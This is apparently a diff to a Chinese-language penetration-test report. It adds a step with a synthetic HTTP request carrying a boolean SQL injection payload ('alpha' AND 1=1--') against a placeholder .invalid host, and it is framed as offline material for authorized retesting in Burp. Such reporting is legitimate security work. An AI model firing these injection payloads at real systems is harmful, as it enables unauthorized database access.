@@ -35,6 +35,10 @@ UNION 请求返回 400，未取得额外数据。字段值读取、数据库版�
 
 离线合成请求样例，不能直接发送到真实目标。以下请求包供渗透测试工程师在授权目标中导入 Burp Repeater 复现或复测；请求包本身不代表已通过 Burp 发送或验证。
 
+步骤 1：提交真条件查询
+
+目标地址：https://report-eval.invalid/api/products?name=alpha%27%20AND%201%3D1--%20
+
 ```http
 GET /api/products?name=alpha%27%20AND%201%3D1--%20 HTTP/1.1
 Host: report-eval.invalid
